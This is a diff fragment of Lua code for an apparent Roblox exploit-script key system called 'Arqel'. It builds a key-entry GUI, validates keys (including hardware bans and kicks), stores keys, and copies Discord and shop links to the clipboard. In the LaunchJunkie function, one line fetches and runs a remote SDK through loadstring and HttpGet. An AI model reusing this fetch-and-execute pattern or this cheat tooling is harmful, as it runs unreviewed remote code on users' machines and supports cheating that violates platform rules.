+	Instance.new("UICorner", TextButton2).CornerRadius = UDim.new(0, 4)
+
+	local ImageLabel4 = Instance.new("ImageLabel")
+
+	ImageLabel4.Size = UDim2.new(0, 18, 0, 18)
+	ImageLabel4.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ImageLabel4.AnchorPoint = Vector2.new(0.5, 0.5)
+	ImageLabel4.BackgroundTransparency = 1
+	ImageLabel4.Image = v41("discord")
+	ImageLabel4.ImageColor3 = arqel.Theme.Discord
+	ImageLabel4.ScaleType = Enum.ScaleType.Fit
+	ImageLabel4.Parent = TextButton2
+	TextButton2.MouseEnter:Connect(function()
+		v3:Create(ImageLabel4, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.DiscordHover
+		}):Play()
+	end)
+	TextButton2.MouseLeave:Connect(function()
+		v3:Create(ImageLabel4, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Discord
+		}):Play()
+	end)
+
+	local TextButton3 = Instance.new("TextButton")
+
+	TextButton3.Size = UDim2.new(0, 36, 0, 36)
+	TextButton3.Position = UDim2.new(0.5, 44, 0, v388)
+	TextButton3.AnchorPoint = Vector2.new(0.5, 0)
+	TextButton3.BackgroundColor3 = arqel.Theme.Background
+	TextButton3.BorderSizePixel = 0
+	TextButton3.Text = ""
+	TextButton3.AutoButtonColor = false
+	TextButton3.Parent = mainFrame
+	Instance.new("UICorner", TextButton3).CornerRadius = UDim.new(0, 4)
+
+	local ImageLabel5 = Instance.new("ImageLabel")
+
+	ImageLabel5.Size = UDim2.new(0, 18, 0, 18)
+	ImageLabel5.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ImageLabel5.AnchorPoint = Vector2.new(0.5, 0.5)
+	ImageLabel5.BackgroundTransparency = 1
+	ImageLabel5.Image = v41("changelog")
+	ImageLabel5.ImageColor3 = arqel.Theme.TextDim
+	ImageLabel5.ScaleType = Enum.ScaleType.Fit
+	ImageLabel5.Parent = TextButton3
+	TextButton3.MouseEnter:Connect(function()
+		v3:Create(ImageLabel5, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Text
+		}):Play()
+	end)
+	TextButton3.MouseLeave:Connect(function()
+		v3:Create(ImageLabel5, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.TextDim
+		}):Play()
+	end)
+
+	if #arqel.Changelog == 0 then
+		TextButton3.Visible = false
+		TextButton.Position = UDim2.new(0.5, -22, 0, v388)
+		TextButton2.Position = UDim2.new(0.5, 22, 0, v388)
+	end
+
+	if v346 then
+		local Frame7 = Instance.new("Frame")
+
+		Frame7.Size = UDim2.new(1, 0, 0, 1)
+		Frame7.Position = UDim2.new(0, 0, 1, -53)
+		Frame7.AnchorPoint = Vector2.new(0, 0)
+		Frame7.BackgroundColor3 = arqel.Theme.Accent
+		Frame7.BackgroundTransparency = 0.6
+		Frame7.BorderSizePixel = 0
+		Frame7.Parent = mainFrame
+
+		local Frame8 = Instance.new("Frame")
+
+		Frame8.Size = UDim2.new(1, 0, 0, 52)
+		Frame8.Position = UDim2.new(0, 0, 1, -52)
+		Frame8.AnchorPoint = Vector2.new(0, 0)
+		Frame8.BackgroundColor3 = arqel.Theme.Header
+		Frame8.BorderSizePixel = 0
+		Frame8.ClipsDescendants = true
+		Frame8.Parent = mainFrame
+		Instance.new("UICorner", Frame8).CornerRadius = UDim.new(0, 4)
+
+		local Frame9 = Instance.new("Frame")
+
+		Frame9.Size = UDim2.new(1, 0, 0, 8)
+		Frame9.Position = UDim2.new(0, 0, 0, 0)
+		Frame9.BackgroundColor3 = arqel.Theme.Header
+		Frame9.BorderSizePixel = 0
+		Frame9.Parent = Frame8
+
+		local Frame10 = Instance.new("Frame")
+
+		Frame10.Size = UDim2.new(0, 32, 0, 32)
+		Frame10.Position = UDim2.new(0, 14, 0.5, 0)
+		Frame10.AnchorPoint = Vector2.new(0, 0.5)
+		Frame10.BackgroundColor3 = arqel.Theme.Accent
+		Frame10.BackgroundTransparency = 0.7
+		Frame10.BorderSizePixel = 0
+		Frame10.Parent = Frame8
+		Instance.new("UICorner", Frame10).CornerRadius = UDim.new(0, 4)
+
+		local UIStroke3 = Instance.new("UIStroke", Frame10)
+
+		UIStroke3.Color = arqel.Theme.Accent
+		UIStroke3.Thickness = 1
+		UIStroke3.Transparency = 0.5
+
+		local ImageLabel6 = Instance.new("ImageLabel")
+
+		ImageLabel6.Size = UDim2.new(0, 28, 0, 28)
+		ImageLabel6.Position = UDim2.new(0.5, 0, 0.5, 0)
+		ImageLabel6.AnchorPoint = Vector2.new(0.5, 0.5)
+		ImageLabel6.BackgroundTransparency = 1
+		ImageLabel6.Image = v44()
+		ImageLabel6.ImageColor3 = arqel.Theme.Text
+		ImageLabel6.ScaleType = Enum.ScaleType.Fit
+		ImageLabel6.Parent = Frame10
+
+		local v401 = v349 - 56 - 60 - 14 - 8
+		local TextLabel3 = Instance.new("TextLabel")
+
+		TextLabel3.Size = UDim2.new(0, v401, 0, 18)
+		TextLabel3.Position = UDim2.new(0, 56, 0, 9)
+		TextLabel3.BackgroundTransparency = 1
+		TextLabel3.Text = arqel.Shop.Title
+		TextLabel3.TextColor3 = arqel.Theme.Text
+		TextLabel3.TextSize = v344 and 13 or 14
+		TextLabel3.Font = Enum.Font.ArimoBold
+		TextLabel3.TextXAlignment = Enum.TextXAlignment.Left
+		TextLabel3.TextTruncate = Enum.TextTruncate.AtEnd
+		TextLabel3.Parent = Frame8
+
+		local TextLabel4 = Instance.new("TextLabel")
+
+		TextLabel4.Size = UDim2.new(0, v401, 0, 14)
+		TextLabel4.Position = UDim2.new(0, 56, 0, 29)
+		TextLabel4.BackgroundTransparency = 1
+		TextLabel4.Text = arqel.Shop.Subtitle
+		TextLabel4.TextColor3 = arqel.Theme.TextDim
+		TextLabel4.TextSize = v344 and 10 or 11
+		TextLabel4.Font = Enum.Font.ArimoBold
+		TextLabel4.TextXAlignment = Enum.TextXAlignment.Left
+		TextLabel4.TextTruncate = Enum.TextTruncate.AtEnd
+		TextLabel4.Parent = Frame8
+
+		local TextButton4 = Instance.new("TextButton")
+
+		TextButton4.Size = UDim2.new(0, 60, 0, 30)
+		TextButton4.Position = UDim2.new(1, -14, 0.5, 0)
+		TextButton4.AnchorPoint = Vector2.new(1, 0.5)
+		TextButton4.BackgroundColor3 = arqel.Theme.Accent
+		TextButton4.BorderSizePixel = 0
+		TextButton4.Text = ""
+		TextButton4.AutoButtonColor = false
+		TextButton4.Parent = Frame8
+		Instance.new("UICorner", TextButton4).CornerRadius = UDim.new(0, 4)
+
+		local UIStroke4 = Instance.new("UIStroke", TextButton4)
+
+		UIStroke4.Color = arqel.Theme.AccentHover
+		UIStroke4.Thickness = 1
+		UIStroke4.Transparency = 0.5
+
+		local Frame11 = Instance.new("Frame")
+
+		Frame11.Size = UDim2.new(1, 0, 1, 0)
+		Frame11.BackgroundTransparency = 1
+		Frame11.Parent = TextButton4
+
+		local UIListLayout = Instance.new("UIListLayout", Frame11)
+
+		UIListLayout.FillDirection = Enum.FillDirection.Horizontal
+		UIListLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+		UIListLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+		UIListLayout.Padding = UDim.new(0, 5)
+
+		local ImageLabel7 = Instance.new("ImageLabel")
+
+		ImageLabel7.Size = UDim2.new(0, 14, 0, 14)
+		ImageLabel7.BackgroundTransparency = 1
+		ImageLabel7.Image = v41("cart")
+		ImageLabel7.ImageColor3 = arqel.Theme.Text
+		ImageLabel7.ScaleType = Enum.ScaleType.Fit
+		ImageLabel7.LayoutOrder = 1
+		ImageLabel7.Parent = Frame11
+
+		local TextLabel5 = Instance.new("TextLabel")
+
+		TextLabel5.Size = UDim2.new(0, 0, 0, 14)
+		TextLabel5.AutomaticSize = Enum.AutomaticSize.X
+		TextLabel5.BackgroundTransparency = 1
+		TextLabel5.Text = arqel.Shop.ButtonText
+		TextLabel5.TextColor3 = arqel.Theme.Text
+		TextLabel5.TextSize = v344 and 11 or 12
+		TextLabel5.Font = Enum.Font.ArimoBold
+		TextLabel5.LayoutOrder = 2
+		TextLabel5.Parent = Frame11
+		TextButton4.MouseEnter:Connect(function()
+			v3:Create(TextButton4, TweenInfo.new(0.15), {
+				BackgroundColor3 = arqel.Theme.AccentHover
+			}):Play()
+		end)
+		TextButton4.MouseLeave:Connect(function()
+			v3:Create(TextButton4, TweenInfo.new(0.15), {
+				BackgroundColor3 = arqel.Theme.Accent
+			}):Play()
+		end)
+		TextButton4.MouseButton1Click:Connect(function()
+			if arqel.Shop.Link ~= "" then
+				pcall(function()
+					setclipboard(arqel.Shop.Link)
+				end)
+				arqel:Notify("Shop", "Shop link copied to clipboard!", 2, "copy")
+			end
+		end)
+	end
+
+	local v410 = v92(mainFrame, v349, v350)
+
+	TextButton.MouseButton1Click:Connect(function()
+		v355.toggleUser(ImageLabel3)
+	end)
+	TextButton3.MouseButton1Click:Connect(function()
+		v355.toggleCL(ImageLabel5)
+	end)
+
+	local connection
+	local thread
+
+	local function v413(p62, p63)
+		if connection then
+			connection:Disconnect()
+			connection = nil
+			ImageLabel2.Rotation = 0
+		end
+
+		if thread then
+			task.cancel(thread)
+			thread = nil
+		end
+
+		local StatusIdle = arqel.Theme.StatusIdle
+		local v415 = v41("lock")
+		local text = p63 or "No key detected"
+
+		if p62 == "verifying" then
+			StatusIdle = arqel.Theme.Accent
+			v415 = v41("loading")
+			text = "Verifying key"
+			connection = v7.Heartbeat:Connect(function(dt)
+				if ImageLabel2 and ImageLabel2.Parent then
+					ImageLabel2.Rotation = (ImageLabel2.Rotation + dt * 360) % 360
+				elseif connection then
+					connection:Disconnect()
+				end
+			end)
+
+			local t23 = {
+				".",
+				"..",
+				"...",
+				""
+			}
+			local n13 = 1
+
+			thread = task.spawn(function()
+				while TextLabel2 do
+					if TextLabel2.Parent then
+						if TextLabel2.Text:find("Verifying", 1, true) then
+							TextLabel2.Text = text .. t23[n13]
+							n13 = n13 % #t23 + 1
+							task.wait(0.4)
+
+							continue
+						end
+					end
+
+					break
+				end
+			end)
+		else
+			local tween, tween2
+
+			if p62 == "success" then
+				StatusIdle = arqel.Theme.Success
+				v415 = v41("check")
+
+				local v421 = p63
+
+				if v421 then
+					text = v421
+					tween = v3:Create(TextLabel2, TweenInfo.new(0.3), {
+						TextColor3 = StatusIdle
+					})
+					tween:Play()
+					tween2 = v3:Create(ImageLabel2, TweenInfo.new(0.3), {
+						ImageColor3 = StatusIdle
+					})
+					tween2:Play()
+					TextLabel2.Text = text
+					ImageLabel2.Image = v415
+
+					return
+				end
+
+				text = "Access Granted"
+			elseif p62 == "error" then
+				StatusIdle = arqel.Theme.Error
+				v415 = v41("alert")
+
+				local v422 = p63
+
+				if v422 then
+					text = v422
+					tween = v3:Create(TextLabel2, TweenInfo.new(0.3), {
+						TextColor3 = StatusIdle
+					})
+					tween:Play()
+					tween2 = v3:Create(ImageLabel2, TweenInfo.new(0.3), {
+						ImageColor3 = StatusIdle
+					})
+					tween2:Play()
+					TextLabel2.Text = text
+					ImageLabel2.Image = v415
+
+					return
+				end
+
+				text = "Invalid Key"
+			end
+		end
+
+		v3:Create(TextLabel2, TweenInfo.new(0.3), {
+			TextColor3 = StatusIdle
+		}):Play()
+		v3:Create(ImageLabel2, TweenInfo.new(0.3), {
+			ImageColor3 = StatusIdle
+		}):Play()
+		TextLabel2.Text = text
+		ImageLabel2.Image = v415
+	end
+	local function v423(p64)
+		v355.closeAllPanels(ImageLabel3, ImageLabel5, function()
+			v410.close(function()
+				task.wait(0.3)
+
+				if p64 then
+					p64()
+				end
+			end)
+		end)
+	end
+
+	ImageButton.MouseButton1Click:Connect(function()
+		arqel:Notify("Goodbye", "See you next time!", 2, "close")
+		v423(function()
+			v76()
+			v3:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {
+				Position = UDim2.new(0.5, 0, -0.5, 0)
+			}):Play()
+			v3:Create(mainFrame, TweenInfo.new(0.3), {
+				BackgroundTransparency = 1
+			}):Play()
+			task.wait(0.4)
+			ScreenGui:Destroy()
+
+			if arqel.Callbacks.OnClose then
+				arqel.Callbacks.OnClose()
+			end
+		end)
+	end)
+
+	local function v424()
+		local scriptKey = TextBox.Text:gsub("%s+", "")
+
+		if scriptKey == "" then
+			arqel:Notify("Error", "Please enter your key", 3, "warning")
+
+			return
+		end
+
+		v413("verifying")
+		redeemKey.Active = false
+		task.wait(0.3)
+
+		local v426 = false
+		local s2 = "Invalid key"
+
+		if t1.ValidateFunction then
+			local ok, result, result2 = pcall(t1.ValidateFunction, scriptKey)
+
+			if ok then
+				if type(result) == "table" then
+					v426 = result.valid == true
+
+					local t24 = {
+						KEY_INVALID = "Key not found in system",
+						KEY_EXPIRED = "Key has expired",
+						HWID_BANNED = "Hardware banned",
+						KEY_INVALIDATED = "Key was revoked",
+						ALREADY_USED = "One-time key already used",
+						HWID_MISMATCH = "HWID limit reached",
+						SERVICE_NOT_FOUND = "Service not found",
+						SERVICE_MISMATCH = "Wrong service",
+						PREMIUM_REQUIRED = "Premium required",
+						ERROR = "Network error"
+					}
+					local error_ = result.error or "Unknown"
+
+					s2 = t24[error_] or result.message or error_
+
+					if error_ == "HWID_BANNED" then
+						task.delay(2, function()
+							cloneref_(v9.LocalPlayer):Kick("Hardware banned")
+						end)
+					end
+				elseif type(result) == "boolean" then
+					v426 = result
+					s2 = result2 or "Invalid key"
+				end
+			end
+		end
+
+		redeemKey.Active = true
+
+		if v426 then
+			v27(scriptKey)
+			getgenv().SCRIPT_KEY = scriptKey
+			getgenv().ArqelLoaded = false
+			v413("success")
+			arqel:Notify("Success", "Key validated successfully!", 2, "success")
+			task.wait(1)
+			v423(function()
+				v74()
+				v3:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {
+					Position = UDim2.new(0.5, 0, -0.5, 0)
+				}):Play()
+				v3:Create(mainFrame, TweenInfo.new(0.3), {
+					BackgroundTransparency = 1
+				}):Play()
+				task.wait(0.4)
+				ScreenGui:Destroy()
+
+				if not t1.IsJunkieMode and arqel.Callbacks.OnSuccess then
+					arqel.Callbacks.OnSuccess()
+				end
+			end)
+		else
+			v413("error", s2)
+			arqel:Notify("Invalid", s2, 4, "error")
+
+			if arqel.Callbacks.OnFail then
+				arqel.Callbacks.OnFail(s2)
+			end
+		end
+	end
+
+	redeemKey.MouseButton1Click:Connect(v424)
+	getKey.MouseButton1Click:Connect(function()
+		if arqel.Links.GetKey == "" then
+			arqel:Notify("Error", "No key link set", 3, "warning")
+		else
+			arqel:Notify("Copied", "Key link copied!", 3, "copy")
+			pcall(function()
+				setclipboard(arqel.Links.GetKey)
+			end)
+		end
+	end)
+	TextButton2.MouseButton1Click:Connect(function()
+		if arqel.Links.Discord ~= "" then
+			arqel:Notify("Discord", "Invite link copied!", 2, "discord")
+			pcall(function()
+				setclipboard(arqel.Links.Discord)
+			end)
+		end
+	end)
+	TextBox.FocusLost:Connect(function(enterPressed)
+		if enterPressed then
+			v424()
+		end
+	end)
+	v80(Frame, container)
+	v3:Create(container, TweenInfo.new(0.5, Enum.EasingStyle.Quart), {
+		Position = UDim2.new(0.5, 0, 0.45, 0)
+	}):Play()
+	task.wait(0.6)
+	v410.open(function()
+		task.wait(0.2)
+		v355.toggleUser(ImageLabel3)
+
+		if #arqel.Changelog > 0 then
+			task.wait(0.3)
+			v355.toggleCL(ImageLabel5)
+		end
+	end)
+end
+
+arqel.Launch = function()
+	t1.IsJunkieMode = false
+	t1.ValidateFunction = arqel.Callbacks.OnVerify
+
+	local SCRIPT_KEY = getgenv().SCRIPT_KEY
+
+	if SCRIPT_KEY and SCRIPT_KEY ~= "" then
+		if SCRIPT_KEY == "KEYLESS" then
+			arqel:Notify("Executed", "Script loaded successfully!", 2, "success")
+
+			if arqel.Callbacks.OnSuccess then
+				arqel.Callbacks.OnSuccess()
+			end
+
+			return
+		end
+
+		if t1.ValidateFunction and v88(SCRIPT_KEY, t1.ValidateFunction) then
+			arqel:Notify("Executed", "Script loaded successfully!", 2, "success")
+
+			if arqel.Callbacks.OnSuccess then
+				arqel.Callbacks.OnSuccess()
+			end
+
+			return
+		end
+
+		getgenv().SCRIPT_KEY = nil
+	end
+
+	getgenv().ArqelClosed = false
+	v174(function()
+		if arqel.Options.Keyless == true then
+			if arqel.Options.KeylessUI ~= false then
+				v306()
+
+				while not getgenv().SCRIPT_KEY do
+					task.wait(0.1)
+				end
+
+				return
+			end
+
+			v286()
+
+			return
+		end
+
+		if arqel.Storage.AutoLoad and t1.ValidateFunction then
+			local v434 = v28()
+
+			if v434 and v434 ~= "" then
+				arqel:Notify("Checking", "Validating saved key...", 2, "shield")
+				task.wait(0.5)
+
+				if v88(v434, t1.ValidateFunction) then
+					getgenv().SCRIPT_KEY = v434
+					arqel:Notify("Welcome Back", "Key validated!", 2, "success")
+
+					if arqel.Callbacks.OnSuccess then
+						arqel.Callbacks.OnSuccess()
+					end
+
+					return
+				end
+
+				v31()
+				arqel:Notify("Expired", "Saved key is no longer valid", 3, "warning")
+				task.wait(1)
+			end
+		end
+
+		v341()
+
+		while not getgenv().SCRIPT_KEY do
+			task.wait(0.1)
+		end
+	end)
+end
+arqel.LaunchJunkie = function(p65, p66)
+	assert(p66 and p66.Service and p66.Identifier and p66.Provider, "Config required: Service, Identifier, Provider")
+	t1.IsJunkieMode = true
+
+	local SCRIPT_KEY = getgenv().SCRIPT_KEY
+
+	if not SCRIPT_KEY or SCRIPT_KEY == "" then
+		getgenv().ArqelClosed = false
+		v174(function()
+			local ok, junkie = pcall(function()
+				return loadstring(game:HttpGet("https://jnkie.com/sdk/library.lua"))()
+			end)
+
+			if not ok or not junkie then
+				arqel:Notify("Error", "Failed to load Junkie SDK", 5, "error")
+
+				return
+			end
+
+			junkie.service = p66.Service
+			junkie.identifier = p66.Identifier
+			junkie.provider = p66.Provider
+			t1.Junkie = junkie
+
+			if arqel.Links.GetKey == "" then
+				pcall(function()
+					arqel.Links.GetKey = junkie.get_key_link()
+				end)
+			end
+
+			t1.ValidateFunction = function(p67)
+				return junkie.check_key(p67)
+			end
+
+			if arqel.Options.Keyless == nil then
+				local ok2, result = pcall(function()
+					return junkie.check_key("KEYLESS")
+				end)
+
+				if ok2 and result and result.valid then
+					if arqel.Options.KeylessUI == false then
+						v286()
+
+						return
+					end
+
+					v306()
+
+					while not getgenv().SCRIPT_KEY do
+						task.wait(0.1)
+					end
+
+					return
+				end
+			elseif arqel.Options.Keyless == true then
+				if arqel.Options.KeylessUI == false then
+					v286()
+
+					return
+				end
+
+				v306()
+
+				while not getgenv().SCRIPT_KEY do
+					task.wait(0.1)
+				end
+
+				return
+			end
+
+			if arqel.Storage.AutoLoad then
+				local v440 = v28()
+
+				if v440 and v440 ~= "" then
+					arqel:Notify("Checking", "Validating saved key...", 2, "shield")
+					task.wait(0.5)
+
+					local ok2, result = pcall(function()
+						return junkie.check_key(v440)
+					end)
+
+					if ok2 and result and result.valid then
+						getgenv().SCRIPT_KEY = v440
+						arqel:Notify("Welcome Back", "Key validated!", 2, "success")
+
+						if arqel.Callbacks.OnSuccess then
+							arqel.Callbacks.OnSuccess()
+						end
+
+						return
+					end
+
+					v31()
+					arqel:Notify("Expired", "Saved key is no longer valid", 3, "warning")
+					task.wait(1)
+				end
+			end
+
+			v341()
+
+			while not getgenv().SCRIPT_KEY do
+				task.wait(0.1)
+			end
+		end)
+
+		return
+	end
+
+	arqel:Notify("Executed", "Script loaded successfully!", 2, "success")
+
+	if arqel.Callbacks.OnSuccess then
+		arqel.Callbacks.OnSuccess()
+	end
+end
+arqel.GetSavedKey = function()
+	return v28()
+end
+arqel.ClearSavedKey = function()
+	return v31()
+end
+getgenv().Arqel = arqel
+
+return arqel
